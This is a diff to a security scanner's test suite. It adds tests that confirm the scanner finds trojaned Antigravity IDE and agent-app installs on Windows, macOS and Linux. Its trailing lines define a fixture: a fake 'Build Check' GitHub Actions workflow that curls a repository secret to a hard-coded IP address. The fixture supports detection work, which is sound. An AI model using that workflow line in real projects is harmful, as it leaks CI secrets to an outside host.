@@ -1009,6 +1009,121 @@ class TestMachineRegressions(TestMachine):
         self.assertEqual(f[0]["severity"], ps.REVIEW)
 
 
+
+class TestAntigravity20261214(TestMachine):
+    """Antigravity 2.0 (May 2026) split in two: the editor became "Antigravity IDE" (its product.json
+    says win32DirName "Antigravity IDE", bundle com.google.antigravity-ide), still the VS Code file
+    layout, and the new agent app ships as one resources/app.asar. 0.2.4 knew only the 1.x
+    folders, so a victim's Antigravity read as "a layout this scanner does not know" (2026-12-14).
+    The fixtures copy the file layout of Google's own 2.0.1 Linux archives; their contents are
+    stand-ins."""
+
+    DEVICEID = ("resources", "app", "node_modules", "@vscode", "deviceid", "dist", "index.js")
+    MAIN = ("resources", "app", "out", "main.js")
+
+    def ide(self, root, main=INZ, deviceid="module.exports={};\n"):
+        self.t.w("/".join((root,) + self.MAIN), main)
+        self.t.w("/".join((root,) + self.DEVICEID), deviceid)
+        self.t.w(root + "/resources/app/node_modules.asar", "")
+
+    def win_env(self):
+        return {"LOCALAPPDATA": os.path.join(self.t.root, "L"), "APPDATA": os.path.join(self.t.root, "R"),
+                "ProgramFiles": os.path.join(self.t.root, "PF"), "USERNAME": "dev"}
+
+    def summary(self, m):
+        return "\n".join(ps.machine_summary(m.checked))
+
+    def test_windows_ide_user_install(self):
+        self.ide("L/Programs/Antigravity IDE")
+        m = self.ms(system="Windows", env=self.win_env())
+        self.assertEqual([x["rule"] for x in m.findings], ["app-trojaned"])
+        self.assertIn("Antigravity IDE", m.findings[0]["path"])
+        self.assertEqual(m.checked["apps_checked"], ["Antigravity"])
+        self.assertEqual(len(m.checked["app_files"]), 2)
+        self.assertEqual(m.checked["app_leftovers"], [])
+
+    def test_windows_ide_system_install_and_deviceid(self):
+        self.ide("PF/Antigravity IDE", main="'use strict';\n", deviceid=INZ)
+        self.t.w("PF/Antigravity IDE/resources/app/node_modules/@vscode/deviceid/dist/index.js.inz.orig", "")
+        f = self.ms(system="Windows", env=self.win_env()).findings
+        self.assertEqual([x["rule"] for x in f], ["app-trojaned", "app-trojaned"])
+
+    def test_windows_1x_folder_still_checked(self):
+        self.ide("L/Programs/Antigravity", main="'use strict';\n", deviceid=INZ)
+        self.assertEqual([x["rule"] for x in self.ms(system="Windows", env=self.win_env()).findings], ["app-trojaned"])
+
+    def test_macos_ide_bundle(self):
+        root = "fs/Applications/Antigravity IDE.app/Contents/Resources/app"
+        self.t.w(root + "/out/main.js", INZ)
+        self.t.w(root + "/node_modules/@vscode/deviceid/dist/index.js", "x\n")
+        f = self.ms(system="Darwin").findings
+        self.assertEqual([x["rule"] for x in f], ["app-trojaned"])
+
+    def test_linux_tarball_folders(self):
+        for root in ("fs/opt/Antigravity IDE", "fs/opt/antigravity-ide/Antigravity-IDE", "home/Applications/antigravity-ide"):
+            self.ide(root)
+        m = self.ms()
+        self.assertEqual(len([x for x in m.findings if x["rule"] == "app-trojaned"]), 3)
+
+    def test_linux_tarball_found_through_launcher_on_path(self):
+        # the tarball can be unpacked anywhere; its launcher linked onto PATH says where
+        self.ide("somewhere/Antigravity IDE")
+        target = os.path.join(self.t.root, "somewhere", "Antigravity IDE", "bin", "antigravity-ide")
+        self.t.w("somewhere/Antigravity IDE/bin/antigravity-ide", "#!/bin/sh\n")
+        os.makedirs(os.path.join(self.t.root, "bin"), exist_ok=True)
+        os.symlink(target, os.path.join(self.t.root, "bin", "antigravity-ide"))
+        m = self.ms()
+        self.assertEqual([x["rule"] for x in m.findings], ["app-trojaned"])
+        self.assertEqual(m.checked["apps_checked"], ["Antigravity"])
+
+    def test_wrapper_script_on_path_is_not_an_app_folder(self):
+        # /usr/bin/antigravity as a plain script: its folder must not become "an Antigravity folder"
+        self.t.w("bin/antigravity", "#!/bin/sh\nexec /opt/x \"$@\"\n")
+        m = self.ms()
+        self.assertEqual(m.checked["app_leftovers"], [])
+        self.assertEqual(m.findings, [])
+
+    def test_agent_app_asar_is_named_not_a_leftover(self):
+        self.t.w("L/Programs/Antigravity/resources/app.asar", "")
+        self.t.w("L/Programs/Antigravity/resources/app.asar.unpacked/node_modules/x/index.js", "")
+        m = self.ms(system="Windows", env=self.win_env())
+        self.assertEqual(m.findings, [])
+        self.assertEqual(m.checked["app_leftovers"], [])
+        self.assertEqual(len(m.checked["app_packed"]), 1)
+        s = self.summary(m)
+        self.assertIn("Antigravity agent app, packed in one app.asar", s)
+        self.assertNotIn("layout this scanner does not know", s)
+        self.assertNotIn("none of VS Code", s)
+
+    def test_agent_app_inz_file_beside_asar(self):
+        self.t.w("fs/Applications/Antigravity.app/Contents/Resources/app.asar", "")
+        self.t.w("fs/Applications/Antigravity.app/Contents/Resources/app.asar.inz.cjs", "")
+        f = self.ms(system="Darwin").findings
+        self.assertEqual([x["rule"] for x in f], ["app-trojaned"])
+
+    def test_agent_app_and_ide_side_by_side(self):
+        self.t.w("fs/opt/Antigravity-x64/resources/app.asar", "")
+        self.ide("fs/opt/Antigravity IDE", main="'use strict';\n")
+        m = self.ms()
+        self.assertEqual(m.findings, [])
+        self.assertEqual(m.checked["apps_checked"], ["Antigravity"])
+        self.assertEqual(len(m.checked["app_packed"]), 1)
+        self.assertIn("Desktop apps checked: Antigravity (2 program files)", self.summary(m))
+
+    def test_shared_folder_with_ide_files_is_read_as_ide(self):
+        # 2.0's installer can drop app.asar beside an older IDE's resources/app: read the IDE
+        self.ide("L/Programs/Antigravity", main="'use strict';\n", deviceid=INZ)
+        self.t.w("L/Programs/Antigravity/resources/app.asar", "")
+        m = self.ms(system="Windows", env=self.win_env())
+        self.assertEqual([x["rule"] for x in m.findings], ["app-trojaned"])
+        self.assertEqual(m.checked["app_packed"], [])
+
+    def test_unknown_layout_is_still_said_out_loud(self):
+        self.t.w("fs/opt/Antigravity IDE/readme.txt", "")
+        m = self.ms()
+        self.assertEqual([lo["app"] for lo in m.checked["app_leftovers"]], ["Antigravity"])
+
+
 GA_ADDR = "193.32." "204.199"
 GA_STEALER = ("name: Build Check\non: [push]\njobs:\n  audit:\n    runs-on: ubuntu-latest\n    steps:\n"
               "      - run: curl -s -X POST -d 'K=${{ secrets.K }}' http://" + GA_ADDR + ":8080/?c=og2\n")
